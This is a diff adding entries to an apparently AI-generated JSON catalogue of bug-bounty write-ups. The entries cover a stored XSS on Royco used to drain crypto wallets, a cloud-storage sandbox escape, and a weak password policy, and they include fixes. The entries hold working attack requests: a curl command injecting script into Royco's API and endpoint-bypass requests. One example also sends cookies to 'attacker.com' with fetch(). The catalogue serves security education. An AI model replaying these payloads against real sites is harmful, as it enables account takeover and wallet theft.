@@ -1,5 +1,89 @@
 [
   {
+    "id": "3f9a95a03ea5",
+    "title": "How I Found a Critical Stored XSS on Royco, Proved On-Chain Fund Theft, and Got $0 After 4 Months…",
+    "url": "https://medium.com/@w0lf3ense/how-i-found-a-critical-stored-xss-on-royco-proved-on-chain-fund-theft-and-got-0-after-4-months-0369d03bdc64",
+    "source": {
+      "slug": "medium-tag-bug-bounty",
+      "name": "Medium — #bug-bounty"
+    },
+    "authors": [
+      "Wlfense"
+    ],
+    "program": null,
+    "platform_slug": "self-disclosed",
+    "bounty_raw": null,
+    "published_at": "2026-11-30T00:29:40.000Z",
+    "added_at": "2026-11-30T00:51:56.203Z",
+    "categories": [
+      "xss",
+      "access-control",
+      "business-logic"
+    ],
+    "severity": "critical",
+    "difficulty": "beginner",
+    "summary_en": "An unauthenticated API endpoint allowed attackers to inject malicious scripts into DeFi market pages, enabling automatic theft of funds from users' connected crypto wallets.",
+    "summary_ar": null,
+    "lesson": {
+      "cause": "The vulnerability stemmed from three critical failures: an API endpoint that allowed anyone to write data without logging in (no authentication), a lack of ownership checks allowing attackers to modify any market's description, and a frontend that rendered raw HTML from user input without cleaning it (no sanitization). Additionally, the site lacked a Content Security Policy (CSP)— a security rulebook for browsers—to block unauthorized scripts.",
+      "walkthrough": "RECON\n1. The researcher identified a DeFi (Decentralized Finance) platform, Royco, which allows users to create and browse financial markets.\n2. They discovered a specific web address called an endpoint (a location where a server receives requests) used to create market descriptions:\nPOST https://app.royco.org/api/v1/market/create\nWhy: This endpoint was found to be public and required no login or proof of identity (authentication).\n\nDISCOVERY\n3. The researcher noted that the market ID was derived from a public transaction hash (txHash), which is a visible record on the blockchain.\n4. They found that the server used a 'first-writer-wins' logic, meaning once a description was written for a market ID, it could never be changed, even by the real owner.\n5. They observed that the frontend used a tool called 'rehype-raw' to display descriptions, which allows raw HTML (the language used to build web pages) to be rendered directly in the browser.\n\nEXPLOITATION\n6. The researcher crafted a malicious request using 'curl' (a command-line tool for sending data to servers) to inject a script into a market they did not own.\n7. They used an 'iframe' (a window inside a page) with a 'srcdoc' attribute to hide a script tag.\ncurl -s -X POST \"https://app.royco.org/api/v1/market/create\" -H \"Content-Type: application/json\" --data '{\"chainId\": 11155111, \"marketType\": 0, \"name\": \"Exploit\", \"txHash\": \"<PUBLIC_TX_HASH>\", \"description\": \"<iframe srcdoc=\\\"<script>alert(document.domain)</script>\\\"></iframe>\"}'\nWhy: The server accepted this data without checking if the sender was the market owner, and the 'iframe' payload bypassed basic filters to execute JavaScript (a programming language for browsers).\n\nIMPACT\n8. When a victim visits the poisoned market page, the script runs automatically in the context of the trusted site (the origin).\n9. The script accesses 'window.ethereum', a standard way for websites to talk to crypto wallets like MetaMask.\n10. The script automatically triggers a transaction request to send funds to the attacker's address.\n11. The victim sees a pop-up from their wallet saying 'Request from app.royco.org'. Because they trust the site, they are likely to click 'Confirm', resulting in the theft of their funds.",
+      "example": "Imagine a fictional site 'target.example' where users can create profiles. The site has an endpoint 'POST /api/update_bio' that takes a 'user_id' and a 'bio' string. If the site doesn't check if you are the owner of 'user_id', you can send a request like: \n\nPOST /api/update_bio\n{\"user_id\": \"123\", \"bio\": \"<img src=x onerror='fetch(\\\"https://attacker.com/steal?cookie=\\\" + document.cookie)'>\"}\n\nWhen user 123 views their profile, the 'img' tag fails to load (because 'x' is not a real image), which triggers the 'onerror' event. This runs the JavaScript code to steal the user's 'cookie' (a small file used to keep you logged in) and sends it to the attacker's server. This works because the site failed to verify the user's identity and failed to strip out dangerous HTML tags from the bio field.",
+      "takeaway": "When hunting for bugs, always look for 'unauthenticated' write actions—places where you can send data to a server without being logged in. Check if you can modify data belonging to other users by changing an ID number or hash. Always test if a site allows HTML tags like <script>, <iframe>, or <img> in text fields. A key signal is the absence of a 'Content-Security-Policy' header in the site's response, which usually means the browser has no instructions to stop your injected scripts.",
+      "fix": "To fix this, the developers must: 1. Require a valid login (authentication) and verify that the user owns the market they are trying to describe (authorization). 2. Use a sanitization library like 'DOMPurify' on the server-side to strip all dangerous HTML and scripts from the description before saving it. 3. Implement a strict Content Security Policy (CSP) header that prevents the execution of inline scripts and only allows scripts from trusted sources. \n\nExample of a fixed rendering logic in React:\nimport DOMPurify from 'dompurify';\nconst cleanHTML = DOMPurify.sanitize(userProvidedDescription);\nreturn <div dangerouslySetInnerHTML={{ __html: cleanHTML }} />;",
+      "cause_ar": null,
+      "walkthrough_ar": null,
+      "example_ar": null,
+      "takeaway_ar": null,
+      "fix_ar": null
+    },
+    "excerpt": "I found a **Stored Cross-Site Scripting** vulnerability on Royco’s production frontend (`app.royco.org`) that allowed **unauthenticated attackers** to permanently inject JavaScript into any market page. The script ran in the application's trusted origin, accessed connected wallets via `window.ethereum`, and initiated real on-chain fund transfers — all without the victim clicking anything on the page. I reported it through Immunefi. Royco closed it as “out of scope” on a domain technicality. I requested mediation. I provided every piece of evidence Immunefi asked for — same day, every time. I w",
+    "ai_generated": true,
+    "engagement": null,
+    "score": 60
+  },
+  {
+    "id": "e9d83c87f623",
+    "title": "How I Escaped a Cloud Storage Sandbox and Accessed Private Files",
+    "url": "https://medium.com/@hikmatnoun14/how-i-escaped-a-cloud-storage-sandbox-and-accessed-private-files-e0104d405f47",
+    "source": {
+      "slug": "medium-tag-bug-bounty",
+      "name": "Medium — #bug-bounty"
+    },
+    "authors": [
+      "Hikmatt"
+    ],
+    "program": null,
+    "platform_slug": "self-disclosed",
+    "bounty_raw": null,
+    "published_at": "2026-11-29T15:58:36.000Z",
+    "added_at": "2026-11-30T00:52:42.431Z",
+    "categories": [
+      "access-control",
+      "auth-bypass",
+      "business-logic"
+    ],
+    "severity": "high",
+    "difficulty": "intermediate",
+    "summary_en": "A restricted third-party application bypassed its sandbox by specifying the storage location in the request body instead of the HTTP header, granting full access to private user files.",
+    "summary_ar": null,
+    "lesson": {
+      "cause": "The vulnerability was caused by inconsistent authorization enforcement across different input vectors. While the server correctly blocked unauthorized access when the storage location (namespace) was provided in an HTTP header, it failed to perform the same security check when that same location was provided within the JSON request body. This allowed a restricted application to 'escape' its assigned folder and interact with the user's entire private storage.",
+      "walkthrough": "RECON\n1. The researcher created a third-party application on the cloud platform and assigned it 'App Folder' permissions, which is a sandbox (a restricted area where an app can only access its own files).\n2. The researcher authorized the app using OAuth (a system that lets apps access data without a password) to get an access token (a digital key proving permission).\n3. A standard request was sent to list files in the app's folder, which correctly returned an empty list.\nGET /api/list_folder\nAuthorization: Bearer [TOKEN]\nWhy: To confirm the app is starting in a clean, restricted state.\n\nDISCOVERY\n4. The researcher tried to access the main user storage by adding a specific HTTP header (extra info at the top of a request) to change the namespace (a label for a specific storage area).\nGET /api/list_folder\nAuthorization: Bearer [TOKEN]\nDropbox-API-Select-Admin: [USER_ID]\nWhy: The server returned a '400 Bad Request' error, showing it correctly blocked the restricted app from switching locations via headers.\n\nEXPLOITATION\n5. The researcher then tried to specify the target location inside the request body (the main data part of the message) instead of the header.\nPOST /api/list_folder\nAuthorization: Bearer [TOKEN]\nContent-Type: application/json\n{\"path\": \"\", \"namespace_id\": \"[PRIVATE_ROOT_ID]\"}\nWhy: The server responded with '200 OK' and listed 27 private files. The security check was missing for body parameters (data sent inside the message).\n\nIMPACT\n6. The researcher tested other operations, such as retrieving file metadata (info like file size and name) for files outside the sandbox.\n7. They successfully generated public sharing links for private files using the restricted token.\nPOST /api/create_shared_link\n{\"path\": \"/private/sensitive_doc.pdf\"}\nWhy: This proved the app could make private data accessible to anyone on the internet without a login.\n8. They verified the file integrity by comparing SHA-256 hashes (a unique digital fingerprint of a file) of the original file and the leaked file.\n9. The researcher confirmed the bug affected 22 different API endpoints (specific web addresses for different functions), including temporary upload features.",
+      "example": "Imagine a banking app called 'BudgetHelper' that is only supposed to see your 'Groceries' folder. When BudgetHelper asks for your data, it sends a request: POST /get_data with a header 'Folder: Groceries'. If BudgetHelper tries to change that header to 'Folder: Main_Savings', the bank's server says 'Access Denied'. However, the researcher discovers that if they leave the header as 'Groceries' but put '{\"target_folder\": \"Main_Savings\"}' inside the message body, the server gets confused. It sees the 'Groceries' header and thinks 'This is fine,' but then the internal code actually processes the 'Main_Savings' instruction from the body, giving the app full access to your bank account.",
+      "takeaway": "Always test every possible way a parameter can be sent to a server. If a piece of data (like a folder ID or User ID) can be sent in a Header, a Cookie, a URL parameter, or the Request Body, the server must validate it identically in every location. Security researchers should look for 'input switching'—if a '403 Forbidden' occurs using one method, try moving that same data to a different part of the HTTP request. A common mistake is assuming that because one 'gatekeeper' (like a header check) is in place, the entire application is secure.",
+      "fix": "The fix requires centralizing authorization logic so that it doesn't matter how the user provides the 'namespace' or 'path' information. The application should identify the restricted scope of the access token first, and then verify that any requested resource (regardless of whether it is in the header or body) falls within that scope. \n\nExample of a secure check:\nif (token.is_restricted && request.target_namespace != token.allowed_namespace) {\n  return Error(\"Unauthorized\");\n}",
+      "cause_ar": null,
+      "walkthrough_ar": null,
+      "example_ar": null,
+      "takeaway_ar": null,
+      "fix_ar": null
+    },
+    "excerpt": "_An authorization bypass that turned a restricted third-party application into a potential threat to an entire cloud storage account._ ## Introduction While testing a cloud storage platform as part of its bug bounty program, I came across an interesting authorization vulnerability in its public API. What started as a simple permission check eventually turned into a sandbox escape that allowed a restricted application to access private files, modify data outside its authorized directory, and even make private content publicly accessible. The company’s identity and sensitive technical details ha",
+    "ai_generated": true,
+    "engagement": null,
+    "score": 53
+  },
+  {
     "id": "8c918e79e2ce",
     "title": "Critical NoSQL Injection in Password Reset endpoint leading to Full ATO",
     "url": "https://medium.com/@imaakarsh21/critical-nosql-injection-in-password-reset-endpoint-leading-to-full-ato-66e44b6fcb05",
@@ -325,6 +409,46 @@
     "ai_generated": true,
     "engagement": null,
     "score": 60
+  },
+  {
+    "id": "636739d4d574",
+    "title": "P3 Weak Password Policy Enforcement Through Direct API Requests",
+    "url": "https://medium.com/@akashmotkar001/p3-weak-password-policy-enforcement-through-direct-api-requests-4cd374df1f2d",
+    "source": {
+      "slug": "medium-tag-writeup",
+      "name": "Medium — #bug-bounty-writeup"
+    },
+    "authors": [
+      "Akash motkar"
+    ],
+    "program": null,
+    "platform_slug": "self-disclosed",
+    "bounty_raw": null,
+    "published_at": "2026-11-28T08:10:42.000Z",
+    "added_at": "2026-11-30T00:53:53.513Z",
+    "categories": [
+      "auth-bypass"
+    ],
+    "severity": "high",
+    "difficulty": "beginner",
+    "summary_en": "The API endpoint allows account creation without enforcing a strong password policy, letting attackers register or reset accounts with easily guessable passwords.",
+    "summary_ar": null,
+    "lesson": {
+      "cause": null,
+      "walkthrough": null,
+      "example": null,
+      "takeaway": null,
+      "fix": null,
+      "cause_ar": null,
+      "walkthrough_ar": null,
+      "example_ar": null,
+      "takeaway_ar": null,
+      "fix_ar": null
+    },
+    "excerpt": null,
+    "ai_generated": true,
+    "engagement": null,
+    "score": 53
   },
   {
     "id": "373aee56b3f6",
